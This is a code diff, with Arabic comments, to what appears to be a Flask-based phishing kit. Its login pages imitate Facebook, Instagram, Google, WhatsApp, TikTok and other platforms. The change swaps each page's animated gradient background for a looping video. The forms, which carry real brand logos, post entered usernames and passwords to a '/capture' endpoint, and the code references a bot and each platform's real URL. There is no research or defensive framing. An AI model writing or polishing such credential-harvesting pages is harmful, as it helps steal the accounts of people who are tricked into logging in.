@@ -34,19 +34,20 @@ def save_users(users):
     except Exception as e:
         print(f"Error saving users: {e}")
 
-# ================= المنصات (مع ألوان الخلفية المتحركة) =================
+# ================= المنصات (روابط فيديو MP4) =================
 PLATFORMS = {
-    "facebook":  {"name": "فيسبوك",   "emoji": "📘", "color": "#1877f2", "bg": "#f0f2f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "c1": "#1877f2", "c2": "#0a58ca", "c3": "#0d6efd", "real_url": "https://m.facebook.com"},
-    "instagram": {"name": "إنستغرام", "emoji": "📸", "color": "#0095f6", "bg": "#fafafa", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "c1": "#833ab4", "c2": "#fd1d1d", "c3": "#fcb045", "real_url": "https://www.instagram.com"},
-    "snapchat":  {"name": "سناب شات", "emoji": "👻", "color": "#fffc00", "bg": "#fffc00", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "c1": "#fffc00", "c2": "#ffd700", "c3": "#ffea00", "real_url": "https://web.snapchat.com"},
-    "telegram":  {"name": "تيليجرام", "emoji": "✈️", "color": "#0088cc", "bg": "#f5f5f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "c1": "#0088cc", "c2": "#005f8f", "c3": "#00a2e8", "real_url": "https://web.telegram.org"},
-    "tiktok":    {"name": "تيك توك",  "emoji": "🎵", "color": "#fe2c55", "bg": "#000000", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "c1": "#000000", "c2": "#fe2c55", "c3": "#25f4ee", "real_url": "https://www.tiktok.com"},
-    "whatsapp":  {"name": "واتساب",   "emoji": "💚", "color": "#25d366", "bg": "#ece5dd", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "c1": "#25d366", "c2": "#128c7e", "c3": "#075e54", "real_url": "https://web.whatsapp.com"},
-    "twitter":   {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "c1": "#1da1f2", "c2": "#0d8ddb", "c3": "#000000", "real_url": "https://twitter.com"},
-    "youtube":   {"name": "يوتيوب",   "emoji": "▶️", "color": "#ff0000", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg", "c1": "#ff0000", "c2": "#cc0000", "c3": "#990000", "real_url": "https://m.youtube.com"},
-    "linkedin":  {"name": "لينكد إن", "emoji": "💼", "color": "#0a66c2", "bg": "#f3f2ef", "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png", "c1": "#0a66c2", "c2": "#004182", "c3": "#0077b5", "real_url": "https://www.linkedin.com"},
-    "pinterest": {"name": "بنترست",   "emoji": "📍", "color": "#e60023", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png", "c1": "#e60023", "c2": "#bd081c", "c3": "#ad081b", "real_url": "https://www.pinterest.com"},
-    "google":    {"name": "جوجل",     "emoji": "🔍", "color": "#4285f4", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "c1": "#4285f4", "c2": "#ea4335", "c3": "#fbbc05", "real_url": "https://accounts.google.com"}
+    # فيديوهات تجريبية من مواقع موثوقة (يمكنك تغييرها لاحقاً)
+    "facebook":  {"name": "فيسبوك",   "emoji": "📘", "color": "#1877f2", "bg": "#f0f2f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://m.facebook.com"},
+    "instagram": {"name": "إنستغرام", "emoji": "📸", "color": "#0095f6", "bg": "#fafafa", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.instagram.com"},
+    "snapchat":  {"name": "سناب شات", "emoji": "👻", "color": "#fffc00", "bg": "#fffc00", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://web.snapchat.com"},
+    "telegram":  {"name": "تيليجرام", "emoji": "✈️", "color": "#0088cc", "bg": "#f5f5f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://web.telegram.org"},
+    "tiktok":    {"name": "تيك توك",  "emoji": "🎵", "color": "#fe2c55", "bg": "#000000", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.tiktok.com"},
+    "whatsapp":  {"name": "واتساب",   "emoji": "💚", "color": "#25d366", "bg": "#ece5dd", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://web.whatsapp.com"},
+    "twitter":   {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://twitter.com"},
+    "youtube":   {"name": "يوتيوب",   "emoji": "▶️", "color": "#ff0000", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://m.youtube.com"},
+    "linkedin":  {"name": "لينكد إن", "emoji": "💼", "color": "#0a66c2", "bg": "#f3f2ef", "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.linkedin.com"},
+    "pinterest": {"name": "بنترست",   "emoji": "📍", "color": "#e60023", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.pinterest.com"},
+    "google":    {"name": "جوجل",     "emoji": "🔍", "color": "#4285f4", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://accounts.google.com"}
 }
 
 # ================= كود البوت =================
@@ -218,30 +219,33 @@ def show_login(platform):
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
     
-    # هنا حركة الألوان المتدرجة المتحركة
+    # هنا سر الفيديو كخلفية
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
     <style>
     body{{
         font-family:Arial,sans-serif; margin:0; padding:0; height:100vh;
-        /* الألوان المتدرجة المتحركة */
-        background: linear-gradient(-45deg, {info['c1']}, {info['c2']}, {info['c3']}, {info['c1']});
-        background-size: 400% 400%;
-        animation: gradientBG 10s ease infinite;
         display:flex; justify-content:center; align-items:center;
+        overflow: hidden; /* يمنع ظهور أي شي خارج الشاشة */
     }}
-    @keyframes gradientBG {{
-        0% {{ background-position: 0% 50%; }}
-        50% {{ background-position: 100% 50%; }}
-        100% {{ background-position: 0% 50%; }}
+    /* الفيديو اللي في الخلفية */
+    .video-bg {{
+        position: absolute;
+        top: 50%; left: 50%;
+        min-width: 100%; min-height: 100%;
+        width: auto; height: auto;
+        transform: translateX(-50%) translateY(-50%);
+        z-index: -2; /* يخليه ورا كل شي */
+        object-fit: cover;
     }}
-    .overlay{{
-        position:absolute; top:0; left:0; width:100%; height:100%;
-        background: rgba(0,0,0,0.2); z-index:1;
+    /* طبقة التعتيم */
+    .overlay {{
+        position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+        background: rgba(0,0,0,0.4); z-index: -1;
     }}
     .box{{
         background:#fff; padding:40px; border-radius:12px; width:340px; text-align:center;
-        box-shadow:0 4px 25px rgba(0,0,0,.4); z-index:2; position:relative;
+        box-shadow:0 4px 25px rgba(0,0,0,.4); z-index:1; position:relative;
     }}
     .logo{{width:70px;margin-bottom:20px}} 
     input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
@@ -249,7 +253,13 @@ def show_login(platform):
     .msg{{color:red;font-size:13px;display:none;margin-bottom:10px;text-align:left;font-weight:bold;}}
     </style></head>
     <body>
+    
+    <!-- الفيديو اللي في الخلفية -->
+    <video class="video-bg" autoplay loop muted playsinline>
+        <source src="{info['video']}" type="video/mp4">
+    </video>
     <div class="overlay"></div>
+
     <div class="box"><img src="{info['logo']}" class="logo">
     <form method="POST" action="/capture" onsubmit="return validateForm()">
     <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
